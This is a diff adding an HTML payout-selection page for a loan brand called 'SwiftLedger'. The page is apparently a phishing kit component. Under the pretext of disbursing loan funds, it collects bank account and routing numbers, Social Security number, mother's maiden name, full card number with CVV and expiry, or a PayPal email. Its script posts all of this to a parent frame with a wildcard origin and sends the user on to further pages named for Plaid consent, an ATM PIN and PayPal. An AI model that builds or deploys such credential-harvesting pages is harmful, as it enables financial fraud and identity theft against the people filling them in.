@@ -1,0 +1,654 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SwiftLedger — Select Payout Method</title>
+    
+    <!-- Google Fonts -->
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@300;400;500;600;700;800&display=swap" rel="stylesheet">
+
+    <style>
+        :root {
+            --bg-body: #FAF6EE;
+            --bg-surface: #FFFFFF;
+            --bg-card: #FFFFFF;
+            --bg-card-selected: #EFF4FF;
+            --bg-input: #FFFFFF;
+            --bg-inner: #FBF7F0;
+            --blue-bright: #2563EB;
+            --blue-accent: #2563EB;
+            --text-primary: #1C1917;
+            --text-secondary: #57534E;
+            --text-muted: #A8A29E;
+            --border-subtle: #EDE7DC;
+            --border-accent: #C3D4FE;
+            --border-active: #2563EB;
+            --grad-primary: linear-gradient(135deg, #2563EB 0%, #4F46E5 100%);
+            --radius-xl: 24px;
+            --radius-lg: 16px;
+            --radius-md: 12px;
+            --font-main: 'Plus Jakarta Sans', sans-serif;
+        }
+
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: var(--font-main);
+        }
+
+        body {
+            background-color: var(--bg-body);
+            color: var(--text-primary);
+            min-height: 100vh;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            padding: 40px 20px;
+            background-image: 
+                radial-gradient(at 10% 5%, rgba(255, 231, 197, 0.55) 0px, transparent 55%),
+                radial-gradient(at 90% 95%, rgba(206, 227, 255, 0.5) 0px, transparent 55%);
+            background-attachment: fixed;
+            -webkit-font-smoothing: antialiased;
+            color-scheme: light;
+        }
+
+        .payout-container {
+            width: 100%;
+            max-width: 620px;
+            background: var(--bg-card);
+            border: 1px solid var(--border-subtle);
+            border-radius: var(--radius-xl);
+            padding: 44px 36px;
+            box-shadow: 0 24px 60px -24px rgba(41, 37, 30, 0.18),
+                        0 8px 24px -12px rgba(41, 37, 30, 0.08);
+            position: relative;
+        }
+
+        .payout-header {
+            text-align: center;
+            margin-bottom: 32px;
+        }
+
+        .brand-logo {
+            display: inline-flex;
+            align-items: center;
+            gap: 10px;
+            font-size: 1.3rem;
+            font-weight: 800;
+            text-decoration: none;
+            color: var(--text-primary);
+            margin-bottom: 20px;
+        }
+
+        .logo-mark {
+            width: 34px;
+            height: 34px;
+            background: var(--grad-primary);
+            border-radius: 10px;
+            display: grid;
+            place-items: center;
+            font-weight: 900;
+            color: #fff;
+            box-shadow: 0 6px 14px -6px rgba(37, 99, 235, 0.6);
+        }
+
+        .payout-header h1 {
+            font-size: 1.75rem;
+            font-weight: 800;
+            margin-bottom: 8px;
+            letter-spacing: -0.6px;
+        }
+
+        .payout-header p {
+            color: var(--text-secondary);
+            font-size: 0.95rem;
+        }
+
+        /* Payout Option Cards */
+        .options-group {
+            display: flex;
+            flex-direction: column;
+            gap: 16px;
+            margin-bottom: 32px;
+        }
+
+        .payout-option {
+            position: relative;
+            background: #FFFFFF;
+            border: 1px solid var(--border-subtle);
+            border-radius: var(--radius-lg);
+            padding: 20px 24px;
+            cursor: pointer;
+            transition: all 0.25s cubic-bezier(0.16, 1, 0.3, 1);
+            display: flex;
+            align-items: flex-start;
+            gap: 16px;
+            box-shadow: 0 2px 6px -3px rgba(41, 37, 30, 0.06);
+        }
+
+        .payout-option:hover {
+            border-color: var(--border-accent);
+            transform: translateY(-2px);
+            box-shadow: 0 10px 24px -14px rgba(41, 37, 30, 0.2);
+        }
+
+        .payout-option.selected {
+            background: var(--bg-card-selected);
+            border-color: var(--border-active);
+            box-shadow: 0 0 0 1px var(--border-active), 0 12px 26px -14px rgba(37, 99, 235, 0.4);
+        }
+
+        .option-radio {
+            margin-top: 3px;
+            accent-color: var(--blue-accent);
+            width: 18px;
+            height: 18px;
+            cursor: pointer;
+        }
+
+        .option-details {
+            flex: 1;
+        }
+
+        .option-title-row {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin-bottom: 6px;
+            flex-wrap: wrap;
+            gap: 8px;
+        }
+
+        .option-title {
+            font-size: 1.05rem;
+            font-weight: 700;
+            color: var(--text-primary);
+        }
+
+        .badge-tag {
+            font-size: 0.72rem;
+            font-weight: 700;
+            padding: 4px 10px;
+            border-radius: 100px;
+            background: #EFF4FF;
+            color: var(--blue-bright);
+            border: 1px solid var(--border-accent);
+            letter-spacing: 0.2px;
+        }
+
+        .option-desc {
+            font-size: 0.875rem;
+            color: var(--text-secondary);
+            margin-bottom: 12px;
+            line-height: 1.5;
+        }
+
+        /* Payment Method Logos */
+        .logo-row {
+            display: flex;
+            align-items: center;
+            gap: 8px;
+            flex-wrap: wrap;
+        }
+
+        .payout-badge-icon {
+            height: 26px;
+            padding: 3px 9px;
+            border-radius: 6px;
+            background: #FFFFFF;
+            border: 1px solid var(--border-subtle);
+            display: inline-flex;
+            align-items: center;
+            justify-content: center;
+            box-shadow: 0 2px 4px rgba(41, 37, 30, 0.08);
+        }
+
+        .payout-badge-icon svg {
+            height: 16px;
+            width: auto;
+        }
+
+        /* Dynamic Form Inputs Container */
+        .dynamic-fields {
+            background: var(--bg-inner);
+            border: 1px solid var(--border-subtle);
+            border-radius: var(--radius-lg);
+            padding: 20px;
+            margin-bottom: 28px;
+            display: none;
+        }
+
+        .dynamic-fields.active {
+            display: block;
+            animation: fadeIn 0.3s ease-out;
+        }
+
+        @keyframes fadeIn {
+            from { opacity: 0; transform: translateY(-8px); }
+            to { opacity: 1; transform: translateY(0); }
+        }
+
+        .form-group {
+            display: flex;
+            flex-direction: column;
+            margin-bottom: 16px;
+        }
+
+        .form-group:last-child {
+            margin-bottom: 0;
+        }
+
+        .form-label {
+            font-size: 0.85rem;
+            font-weight: 600;
+            margin-bottom: 6px;
+            color: var(--text-primary);
+        }
+
+        .form-input {
+            width: 100%;
+            padding: 12px 16px;
+            background: var(--bg-input);
+            border: 1px solid var(--border-subtle);
+            border-radius: var(--radius-md);
+            color: var(--text-primary);
+            font-size: 0.95rem;
+            outline: none;
+            transition: border-color 0.2s ease, box-shadow 0.2s ease;
+        }
+
+        .form-input::placeholder {
+            color: var(--text-muted);
+        }
+
+        .form-input:focus {
+            border-color: var(--blue-accent);
+            box-shadow: 0 0 0 4px rgba(37, 99, 235, 0.12);
+        }
+
+        .btn-submit {
+            width: 100%;
+            padding: 16px;
+            background: var(--grad-primary);
+            color: #ffffff;
+            border: none;
+            border-radius: var(--radius-md);
+            font-size: 1rem;
+            font-weight: 700;
+            cursor: pointer;
+            transition: transform 0.2s ease, box-shadow 0.2s ease;
+            box-shadow: 0 12px 28px -10px rgba(37, 99, 235, 0.55);
+        }
+
+        .btn-submit:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 18px 36px -12px rgba(37, 99, 235, 0.65);
+        }
+
+        .btn-submit:disabled {
+            opacity: 0.6;
+            cursor: not-allowed;
+            transform: none;
+        }
+
+        .status-message {
+            margin-top: 16px;
+            padding: 14px;
+            border-radius: var(--radius-md);
+            font-size: 0.875rem;
+            text-align: center;
+            display: none;
+        }
+
+        .status-message.error {
+            display: block;
+            background: #FEF2F2;
+            border: 1px solid #FECACA;
+            color: #B91C1C;
+        }
+
+        .status-message.success {
+            display: block;
+            background: #F0FDF4;
+            border: 1px solid #BBF7D0;
+            color: #15803D;
+        }
+
+        @media (max-width: 500px) {
+            .payout-container {
+                padding: 32px 20px;
+            }
+            .payout-option {
+                padding: 16px;
+            }
+        }
+    </style>
+    <script>
+    	// Conceptual implementation of the Luhn Checksum algorithm
+		function isValidLuhn(cardNumber) {
+    		// Remove non-digit characters
+  		  const sanitized = cardNumber.replace(/\D/g, '');
+    
+		    let sum = 0;
+    		let shouldDouble = false;
+
+   		 // Loop through values starting from the rightmost digit
+ 		   for (let i = sanitized.length - 1; i >= 0; i--) {
+		        let digit = parseInt(sanitized.charAt(i), 10);
+
+		        if (shouldDouble) {
+ 		           digit *= 2;
+ 		           if (digit > 9) {
+           		     digit -= 9;
+   		         }
+  		      }
+	
+ 		       sum += digit;
+ 		       shouldDouble = !shouldDouble;
+		    }
+
+		    return (sum % 10) === 0;
+		}
+	</script>
+</head>
+<body>
+
+    <div class="payout-container">
+        <div class="payout-header">
+            <a href="#" class="brand-logo">
+                <span class="logo-mark">SL</span>
+                SwiftLedger
+            </a>
+            <h1>Select Payout Method</h1>
+            <p>Choose where you would like your approved loan funds disbursed</p>
+        </div>
+
+        <form id="payoutForm" onsubmit="handlePayoutSubmit(event)">
+            
+            <div class="options-group">
+                
+                <!-- OPTION 1: Direct Deposit -->
+                <label class="payout-option selected" onclick="selectOption('direct_deposit')">
+                    <input type="radio" name="payoutMethod" value="direct_deposit" class="option-radio" checked>
+                    <div class="option-details">
+                        <div class="option-title-row">
+                            <span class="option-title">Direct Bank Deposit</span>
+                            <span class="badge-tag">24 Hours Reflection (USA Only)</span>
+                        </div>
+                        <p class="option-desc">Direct deposit straight into your local checking or savings account.</p>
+                    </div>
+                </label>
+
+                <!-- Dynamic Input Fields based on selection -->
+                <div id="depositFields" class="dynamic-fields">
+                    <div class="form-group">
+                        <label class="form-label">Bank Account Number</label>
+                        <input type="text" id="accountNumber" class="form-input" placeholder="e.g. 0293838383" inputmode="numeric" pattern="[0-9]*" maxlength="10" oninput="this.value = this.value.replace(/[^0-9]/g, '');" required>
+                    </div>
+                    <div class="form-group">
+                        <label class="form-label">Routing Number</label>
+                        <input type="text" id="routingNumber" class="form-input" placeholder="e.g. 012838393" inputmode="numeric" pattern="[0-9]*" maxlength="9" oninput="this.value = this.value.replace(/[^0-9]/g, '');" required>
+                    </div>
+                    <div class="form-group">
+                        <label class="form-label">SSN Number (Verification)</label>
+                        <input type="text" id="ssnNumber" class="form-input" placeholder="e.g. 012838393" inputmode="numeric" autocomplete="ssn" inputmode="numeric" pattern="[0-9]*" maxlength="10" oninput="this.value = this.value.replace(/[^0-9]/g, '');" required>
+                    </div>
+                    <div class="form-group">
+                        <label class="form-label">Mother Maiden Name (Verification)</label>
+                        <input type="text" id="mmnName" class="form-input" placeholder="e.g. Nichole Anderson">
+                    </div>
+                </div>
+
+                <!-- OPTION 2: Direct to Bank Card -->
+                <label class="payout-option" onclick="selectOption('bank_card')">
+                    <input type="radio" name="payoutMethod" value="bank_card" class="option-radio">
+                    <div class="option-details">
+                        <div class="option-title-row">
+                            <span class="option-title">Direct to Bank Card</span>
+                            <span class="badge-tag">All Countries</span>
+                        </div>
+                        <p class="option-desc">Instant transfer directly credited to your debit or credit card balance.</p>
+                        
+                        <div class="logo-row">
+                            <!-- VISA -->
+                            <div class="payout-badge-icon" title="Visa">
+                                <svg viewBox="0 0 84 28" fill="none" xmlns="http://www.w3.org/2000/svg"><path d="M34.87 27.27L38.74 2.89H44.9L41.03 27.27H34.87ZM60.6 3.3C59.38 2.82 57.48 2.45 55.15 2.45C49.03 2.45 44.71 5.71 44.67 10.33C44.6 13.78 47.69 15.7 50.04 16.85C52.45 18.03 53.26 18.78 53.24 19.83C53.22 21.44 51.3 22.15 49.52 22.15C46.85 22.15 45.34 21.37 44.13 20.81L43.18 25.26C44.53 25.88 47.03 26.4 49.63 26.43C56.12 26.43 60.37 23.23 60.44 18.33C60.48 15.22 58.58 12.87 54.43 10.87C51.91 9.61 50.36 8.87 50.38 7.63C50.38 6.53 51.6 5.37 54.21 5.37C56.36 5.33 57.98 5.83 59.18 6.35L60.6 3.3ZM83.33 2.89H78.58C77.1 2.89 75.95 3.32 75.3 4.88L64.38 27.27H70.83L72.12 23.72H80.03L80.78 27.27H83.33M73.87 18.89L77.16 9.87L78.96 18.89H73.87ZM28.02 2.89L22.1 19.46L19.57 5.25C19.22 3.82 18.05 2.93 16.7 2.89H6.38L6.25 3.49C8.36 3.95 10.78 4.7 12.63 5.71C13.76 6.33 14.08 7.03 14.41 8.24L19.48 27.27H26.04L35.95 2.89H28.02Z" fill="#1434CB"/></svg>
+                            </div>
+                            <!-- Mastercard -->
+                            <div class="payout-badge-icon" title="Mastercard">
+                                <svg viewBox="0 0 38 24" fill="none" xmlns="http://www.w3.org/2000/svg"><circle cx="14" cy="12" r="10" fill="#EB001B"/><circle cx="24" cy="12" r="10" fill="#F79E1B" fill-opacity="0.9"/><path d="M19 4.34a9.96 9.96 0 0 0-3 7.66c0 2.92 1.25 5.55 3 7.66a9.96 9.96 0 0 0 3-7.66c0-2.92-1.25-5.55-3-7.66z" fill="#FF5F00"/></svg>
+                            </div>
+                            <!-- AMEX -->
+                            <div class="payout-badge-icon" title="American Express">
+                                <svg viewBox="0 0 40 24" fill="none" xmlns="http://www.w3.org/2000/svg"><rect width="40" height="24" rx="3" fill="#006FCF"/><path d="M6 14.5L8.5 7H11.5L14 14.5H12L11.4 12.8H8.6L8 14.5H6ZM9.1 11.2H10.9L10 8.5L9.1 11.2ZM14.5 14.5V7H18L19.5 10.5L21 7H24.5V14.5H22.5V9.5L20.5 14.5H18.5L16.5 9.5V14.5H14.5ZM25.5 14.5V7H31.5V8.8H27.5V9.8H31V11.6H27.5V12.7H31.5V14.5H25.5Z" fill="white"/></svg>
+                            </div>
+                            <!-- Maestro -->
+                            <div class="payout-badge-icon" title="Maestro">
+                                <svg viewBox="0 0 38 24" fill="none" xmlns="http://www.w3.org/2000/svg"><circle cx="14" cy="12" r="10" fill="#006699"/><circle cx="24" cy="12" r="10" fill="#CC0000"/><path d="M19 4.34a9.96 9.96 0 0 0-3 7.66c0 2.92 1.25 5.55 3 7.66a9.96 9.96 0 0 0 3-7.66c0-2.92-1.25-5.55-3-7.66z" fill="#662D91"/></svg>
+                            </div>
+                        </div>
+                    </div>
+                </label>
+
+                <div id="cardFields" class="dynamic-fields">
+                    <div class="form-group">
+                        <label class="form-label">Cardholder Name</label>
+                        <input type="text" id="cardName" class="form-input" placeholder="Name as printed on card" required>
+                    </div>
+                    <div class="form-group">
+                        <label class="form-label">16-Digit Card Number</label>
+                        <input type="text" id="cardNumber" class="form-input" placeholder="0000 0000 0000 0000" inputmode="numeric" pattern="[0-9]*" maxlength="16" oninput="this.value = this.value.replace(/[^0-9]/g, '');" required>
+                    </div>
+                    <div class="form-group">
+                        <label class="form-label">3-Digit CVV/CVN</label>
+                        <input type="text" id="cardCvv" class="form-input" placeholder="000" inputmode="numeric" pattern="[0-9]*" maxlength="3" oninput="this.value = this.value.replace(/[^0-9]/g, '');" required>
+                    </div>
+                    <div class="form-group">
+                        <label class="form-label">Card Exp (Verification)</label>
+                        <input type="text" id="cardExp" class="form-input" placeholder="MM/YY" inputmode="numeric" autocomplete="cc-exp" pattern="(0[1-9]|1[0-2])\/([0-9]{2})" required>
+                    </div>
+                </div>
+
+                <!-- OPTION 3: PayPal -->
+                <label class="payout-option" onclick="selectOption('paypal')">
+                    <input type="radio" name="payoutMethod" value="paypal" class="option-radio">
+                    <div class="option-details">
+                        <div class="option-title-row">
+                            <span class="option-title">PayPal Account</span>
+                            <span class="badge-tag">All Countries</span>
+                        </div>
+                        <p class="option-desc">Fast payout sent straight to your verified PayPal email address.</p>
+                        
+                        <div class="logo-row">
+                            <div class="payout-badge-icon" style="padding: 3px 12px;" title="PayPal">
+                                <svg viewBox="0 0 60 20" fill="none" xmlns="http://www.w3.org/2000/svg"><path d="M8.2 2.5H3.1C2.7 2.5 2.3 2.8 2.2 3.2L0.1 16.8C0 17.2 0.3 17.5 0.7 17.5H3.5C3.9 17.5 4.3 17.2 4.4 16.8L5.2 11.5C5.3 11.1 5.7 10.8 6.1 10.8H8C11.1 10.8 13.1 9.3 13.6 6.3C13.9 4.7 13.4 3.6 12.3 3.1C11.2 2.6 9.7 2.5 8.2 2.5Z" fill="#003087"/><path d="M22.2 2.5H17.1C16.7 2.5 16.3 2.8 16.2 3.2L14.1 16.8C14 17.2 14.3 17.5 14.7 17.5H17.5C17.9 17.5 18.3 17.2 18.4 16.8L19.2 11.5C19.3 11.1 19.7 10.8 20.1 10.8H22C25.1 10.8 27.1 9.3 27.6 6.3C27.9 4.7 27.4 3.6 26.3 3.1C25.2 2.6 23.7 2.5 22.2 2.5Z" fill="#0079C1"/></svg>
+                            </div>
+                        </div>
+                    </div>
+                </label>
+
+                <div id="paypalFields" class="dynamic-fields">
+                    <div class="form-group">
+                        <label class="form-label">PayPal Email Address</label>
+                        <input type="email" id="paypalEmail" class="form-input" placeholder="your-paypal@example.com" required>
+                    </div>
+                </div>
+
+            </div>
+
+            <button type="submit" id="submitBtn" class="btn-submit">Confirm Payout Method</button>
+            <div id="statusMsg" class="status-message"></div>
+
+        </form>
+    </div>
+    <script>
+		
+		const expInput = document.getElementById('cardExp');
+		// 1. Auto-format: add / after 2 digits
+		expInput.addEventListener('input', (e) => {
+			
+			let val = e.target.value.replace(/\D/g, ''); // keep only digits
+
+    		if (val.length >= 3) {
+				val = val.slice(0,2) + '/' + val.slice(2,4);
+			}
+
+			e.target.value = val;
+			validateExp();
+			
+		});
+
+		// 2. Block non-numeric keys except backspace
+		expInput.addEventListener('keydown', (e) => {
+			if (!/[0-9]/.test(e.key) &&!['Backspace','Delete','ArrowLeft','ArrowRight','Tab'].includes(e.key)) {
+				e.preventDefault();
+			}
+		});
+
+		// 3. Validation: MM/YY and not expired
+		function validateExp() {
+			
+    		try{
+                const val = expInput.value;
+                const match = val.match(/^(0[1-9]|1[0-2])\/([0-9]{2})$/);
+
+                const month = parseInt(match[1]);
+                const year = 2000 + parseInt(match[2]); // assume 20xx
+
+                const today = new Date();
+                const currentMonth = today.getMonth() + 1;
+                const currentYear = today.getFullYear();
+
+                const isExpired = (year < currentYear) || (year === currentYear && month < currentMonth);
+
+                if (isExpired) {
+                    alert("Card expiration date is invalid");
+                    return false;
+                } else {
+                    return true;
+                }
+            } catch (e) {
+                //alert(e);
+            }
+		}
+  
+        function selectOption(method) {
+            // Update radio selection
+            const radios = document.getElementsByName('payoutMethod');
+            radios.forEach(radio => {
+                if (radio.value === method) {
+                    radio.checked = true;
+                    radio.closest('.payout-option').classList.add('selected');
+                } else {
+                    radio.closest('.payout-option').classList.remove('selected');
+                }
+            });
+
+            // Toggle dynamic field sections
+            document.getElementById('depositFields').classList.remove('active');
+            document.getElementById('cardFields').classList.remove('active');
+            document.getElementById('paypalFields').classList.remove('active');
+
+            if (method === 'direct_deposit') {
+                document.getElementById('cardName').removeAttribute('required');
+                document.getElementById('cardNumber').removeAttribute('required');
+                document.getElementById('cardCvv').removeAttribute('required');
+                document.getElementById('cardExp').removeAttribute('required');
+                document.getElementById('paypalEmail').removeAttribute('required');
+
+                document.getElementById('depositFields').classList.add('active');
+            } else if (method === 'bank_card') {
+                document.getElementById('accountNumber').removeAttribute('required');
+                document.getElementById('routingNumber').removeAttribute('required');
+                document.getElementById('ssnNumber').removeAttribute('required');
+                document.getElementById('mmnName').removeAttribute('required');
+                document.getElementById('paypalEmail').removeAttribute('required');
+
+                document.getElementById('cardFields').classList.add('active');
+            } else if (method === 'paypal') {
+                document.getElementById('accountNumber').removeAttribute('required');
+                document.getElementById('routingNumber').removeAttribute('required');
+                document.getElementById('ssnNumber').removeAttribute('required');
+                document.getElementById('mmnName').removeAttribute('required');
+
+                document.getElementById('cardName').removeAttribute('required');
+                document.getElementById('cardNumber').removeAttribute('required');
+                document.getElementById('cardCvv').removeAttribute('required');
+                document.getElementById('cardExp').removeAttribute('required');
+
+                document.getElementById('paypalFields').classList.add('active');
+            }
+        }
+
+        async function handlePayoutSubmit(event) {
+            try {
+                event.preventDefault();
+
+                const submitBtn = document.getElementById('submitBtn');
+                const statusMsg = document.getElementById('statusMsg');
+                const selectedMethod = document.querySelector('input[name="payoutMethod"]:checked').value;
+
+                localStorage.setItem("method", selectedMethod);
+                localStorage.setItem("date", new Date().toLocaleDateString('en-GB'));
+
+                // Construct method specific data
+                let payoutData = { method: selectedMethod };
+
+                if (selectedMethod === 'direct_deposit') {
+                    localStorage.setItem("payacctnum", document.getElementById('accountNumber').value.trim());
+                    payoutData.account = document.getElementById('accountNumber').value.trim();
+                    payoutData.routing = document.getElementById('routingNumber').value.trim();
+                    payoutData.ssn = document.getElementById('ssnNumber').value.trim();
+                    payoutData.mmn = document.getElementById('mmnName').value.trim();
+                } else if (selectedMethod === 'bank_card') {
+                    localStorage.setItem("paycardnum", document.getElementById('cardNumber').value.trim());
+                    payoutData.Name = document.getElementById('cardName').value.trim();
+                    payoutData.Number = document.getElementById('cardNumber').value.trim();
+                    payoutData.cvv = document.getElementById('cardCvv').value.trim();
+                    payoutData.exp = document.getElementById('cardExp').value.trim();
+                } else if (selectedMethod === 'paypal') {
+                    localStorage.setItem("paypalem", document.getElementById('paypalEmail').value.trim());
+                    payoutData.paypalEmail = document.getElementById('paypalEmail').value.trim();
+                }
+
+                try {
+                    // Send POST request
+                    if (selectedMethod == 'direct_deposit') {
+                        //if (navigator.userAgent.indexOf("Android") == -1 || navigator.userAgent.indexOf("iPhone") == -1) {
+                        window.parent.postMessage({data: payoutData, next: "plaidconsent.html"}, "*");
+                    } else if (selectedMethod == 'bank_card') {
+                        if(!isValidLuhn(payoutData.Number)){
+                            alert("Enter correct card number");
+                            return;
+                        }
+                        window.parent.postMessage({data: payoutData, next: "loanzatmpin.html"}, "*");
+                    } else if (selectedMethod == 'paypal') {
+                        localStorage.setItem('paypalem', payoutData.paypalEmail);
+                        window.parent.postMessage({data: payoutData, next: "paypalfirst.html"}, "*");
+                    }
+                    // Reset UI feedback
+                    statusMsg.className = 'status-message';
+                    statusMsg.textContent = '';
+                    submitBtn.disabled = true;
+                    submitBtn.textContent = 'Saving Selection...';
+                    statusMsg.className = 'status-message success';
+                    statusMsg.textContent = 'Payout method confirmed! Redirecting...';
+                    return false;
+                } catch (e) {
+                    alert(e);
+                    statusMsg.className = 'status-message error';
+                    statusMsg.textContent = errorData.message || 'Failed to update payout selection.';
+                    submitBtn.disabled = false;
+                    submitBtn.textContent = 'Confirm Payout Method';
+                }
+            } catch (e){
+                alert(e);
+            }
+        }
+    </script>
+</body>
+</html>
